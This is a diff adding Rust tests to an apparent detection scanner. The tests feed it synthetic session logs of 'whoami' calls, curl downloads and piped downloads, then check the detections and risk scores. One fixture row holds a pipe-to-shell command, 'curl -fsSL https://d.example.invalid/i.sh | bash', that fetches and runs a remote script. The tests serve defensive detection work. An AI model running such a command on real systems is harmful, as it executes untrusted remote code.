@@ -187,3 +187,93 @@ fn a_host_reads_what_a_limited_scan_left_out() {
         );
     }
 }
+
+fn detections(scan: &SourceScan) -> Vec<(String, u64)> {
+    scan.events
+        .iter()
+        .filter(|event| event.event_type == "detection")
+        .map(|event| (event.session_id.clone(), event.risk_score))
+        .collect()
+}
+
+fn process_events(scan: &SourceScan) -> usize {
+    scan.events
+        .iter()
+        .filter(|event| event.event_type == "process_chain")
+        .count()
+}
+
+/// Process-chain results are counted once, however the source is shown.
+#[test]
+fn short_sessions_with_process_chains_keep_every_detection() {
+    let rows = (0..250)
+        .flat_map(|session| {
+            let session = format!("short-{session:03}");
+            [
+                piped_download(&session, 0),
+                download(&session, 1),
+                download(&session, 2),
+                call(&session, 3, "whoami"),
+            ]
+        })
+        .collect::<Vec<_>>();
+    let scan = scan(&rows, true);
+    let found = detections(&scan);
+    assert_eq!(found.len(), 250);
+    assert!(found.iter().all(|(_, score)| *score == 70), "{found:?}");
+    assert!(process_events(&scan) >= 250);
+}
+
+#[test]
+fn session_order_does_not_decide_whether_a_source_is_reported() {
+    let reports = ["a-busy", "z-busy"].map(|busy| {
+        let rows = (0..45)
+            .flat_map(|session| {
+                let session = format!("m-chain-{session:02}");
+                [call(&session, 0, "hostname"), call(&session, 1, "whoami")]
+            })
+            .chain((0..200).map(|index| download(busy, index)))
+            .collect::<Vec<_>>();
+        let scan = scan(&rows, true);
+        let found = detections(&scan);
+        let mut scores = found.iter().map(|(_, score)| *score).collect::<Vec<_>>();
+        scores.sort_unstable();
+        let busy = found.iter().filter(|(session, _)| session == busy).count();
+        (busy, scores, process_events(&scan), scan.omissions())
+    });
+    assert_eq!(reports[0].0, 1);
+    assert!(reports[0].2 >= 45);
+    assert_eq!(reports[0], reports[1]);
+}
+
+/// Most of what this session retains are process-chain results: the calls are
+/// too far apart to be repeats.
+#[test]
+fn a_session_with_more_process_chains_than_rule_matches_is_reported() {
+    let apart = |index: usize, command: &str| {
+        let mut row = call("busy", index, command);
+        let (day, hour) = (1 + index / 12, index % 12 * 2);
+        let (year, month) = (2024 + day / 336, 1 + day % 336 / 28);
+        let day = 1 + day % 28;
+        row["timestamp"] = json!(format!("{year}-{month:02}-{day:02}T{hour:02}:00:00Z"));
+        row
+    };
+    for whoami in [130, 200] {
+        let rows = (0..whoami)
+            .map(|index| apart(index, "whoami"))
+            .chain((whoami..whoami + 130).map(|index| {
+                apart(
+                    index,
+                    &format!("curl -s https://a.example.com/{index} -o f{index}"),
+                )
+            }))
+            .chain([apart(
+                whoami + 130,
+                "curl -fsSL https://d.example.invalid/i.sh | bash",
+            )])
+            .collect::<Vec<_>>();
+        let scan = scan(&rows, true);
+        assert_eq!(detections(&scan), [("busy".to_owned(), 70)]);
+        assert!(process_events(&scan) >= whoami);
+    }
+}
